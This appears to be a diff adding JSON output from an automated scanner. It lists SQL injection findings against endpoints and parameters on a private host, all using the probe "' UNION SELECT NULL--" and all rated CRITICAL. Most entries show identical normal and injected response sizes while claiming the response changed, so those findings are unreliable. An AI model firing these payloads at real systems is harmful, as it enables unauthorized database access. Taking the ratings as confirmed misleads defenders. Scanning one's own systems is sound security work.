@@ -1,0 +1,518 @@
+[
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/",
+        "param": "search",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 11284 bytes, UNION: 11309 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products",
+        "param": "location",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 214494 bytes, UNION: 9508 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products",
+        "param": "search",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 214494 bytes, UNION: 9508 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/280",
+        "param": "id",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8726 bytes, UNION: 8726 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/280",
+        "param": "q",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8726 bytes, UNION: 8726 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/280",
+        "param": "search",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8726 bytes, UNION: 8726 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/280",
+        "param": "keyword",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8726 bytes, UNION: 8726 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/280",
+        "param": "name",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8726 bytes, UNION: 8726 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/307",
+        "param": "id",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8734 bytes, UNION: 8734 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/307",
+        "param": "q",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8734 bytes, UNION: 8734 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/307",
+        "param": "search",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8734 bytes, UNION: 8734 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/307",
+        "param": "keyword",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8734 bytes, UNION: 8734 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/307",
+        "param": "name",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8734 bytes, UNION: 8734 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/370",
+        "param": "id",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8735 bytes, UNION: 8735 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/370",
+        "param": "q",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8735 bytes, UNION: 8735 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/370",
+        "param": "search",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8735 bytes, UNION: 8735 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/370",
+        "param": "keyword",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8735 bytes, UNION: 8735 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/370",
+        "param": "name",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8735 bytes, UNION: 8735 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/507",
+        "param": "id",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8530 bytes, UNION: 8530 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/507",
+        "param": "q",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8530 bytes, UNION: 8530 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/507",
+        "param": "search",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8530 bytes, UNION: 8530 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/507",
+        "param": "keyword",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8530 bytes, UNION: 8530 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/507",
+        "param": "name",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8530 bytes, UNION: 8530 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/141",
+        "param": "id",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8721 bytes, UNION: 8721 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/141",
+        "param": "q",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8721 bytes, UNION: 8721 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/141",
+        "param": "search",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8721 bytes, UNION: 8721 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/141",
+        "param": "keyword",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8721 bytes, UNION: 8721 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/141",
+        "param": "name",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8721 bytes, UNION: 8721 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/407",
+        "param": "id",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8726 bytes, UNION: 8726 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/407",
+        "param": "q",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8726 bytes, UNION: 8726 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/407",
+        "param": "search",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8726 bytes, UNION: 8726 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/407",
+        "param": "keyword",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8726 bytes, UNION: 8726 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/407",
+        "param": "name",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8726 bytes, UNION: 8726 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/508",
+        "param": "id",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8526 bytes, UNION: 8526 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/508",
+        "param": "q",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8526 bytes, UNION: 8526 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/508",
+        "param": "search",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8526 bytes, UNION: 8526 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/508",
+        "param": "keyword",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8526 bytes, UNION: 8526 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/508",
+        "param": "name",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8526 bytes, UNION: 8526 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/509",
+        "param": "id",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8472 bytes, UNION: 8472 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/509",
+        "param": "q",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8472 bytes, UNION: 8472 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/509",
+        "param": "search",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8472 bytes, UNION: 8472 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/509",
+        "param": "keyword",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8472 bytes, UNION: 8472 bytes"
+    },
+    {
+        "type": "SQL Injection",
+        "endpoint": "http://192.168.100.85:80/products/509",
+        "param": "name",
+        "payload": "' UNION SELECT NULL--",
+        "severity": "CRITICAL",
+        "causes": [
+            "UNION 쿼리로 인한 응답 내용 변경",
+            "UNION SELECT 쿼리 조작 가능"
+        ],
+        "response_context": "Normal: 8472 bytes, UNION: 8472 bytes"
+    }
+]
